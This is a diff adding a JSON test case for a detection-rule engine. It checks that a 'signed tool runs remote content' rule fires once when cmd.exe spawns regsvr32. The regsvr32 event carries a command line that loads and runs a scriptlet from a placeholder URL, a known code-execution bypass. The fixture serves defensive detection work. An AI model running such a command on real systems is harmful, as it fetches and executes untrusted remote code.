@@ -1,0 +1,34 @@
+{
+  "id": "SC104",
+  "title": "regsvr32 runs a scriptlet from an address",
+  "track": "rule",
+  "expected_detection_source": "rule",
+  "rule_id": "rule.signed_tool_runs_remote_content",
+  "description": "Positive: regsvr32.exe is given the address of a scriptlet to run. rule.signed_tool_runs_remote_content matches, and exactly one alert is emitted with final_score 0.75; no other rule of the 69 fires. Run in CI by rules_ac_003 against the whole rule set.",
+  "input": {
+    "cges_events": [
+      {
+        "activity_id": 1,
+        "process_name": "cmd.exe",
+        "image_file_name": "C:\\Windows\\System32\\cmd.exe",
+        "process_pid": 9208,
+        "process_parent_pid": 1030
+      },
+      {
+        "activity_id": 1,
+        "process_name": "regsvr32.exe",
+        "image_file_name": "C:\\Windows\\System32\\regsvr32.exe",
+        "process_pid": 9209,
+        "process_parent_pid": 9208,
+        "process_command_line": "regsvr32 /s /n /u /i:https://files.example/a.sct scrobj.dll"
+      }
+    ]
+  },
+  "expected": {
+    "alert": true,
+    "alert_count": 1,
+    "rule_id": "rule.signed_tool_runs_remote_content",
+    "detection_source": "rule",
+    "final_score": 0.75
+  }
+}
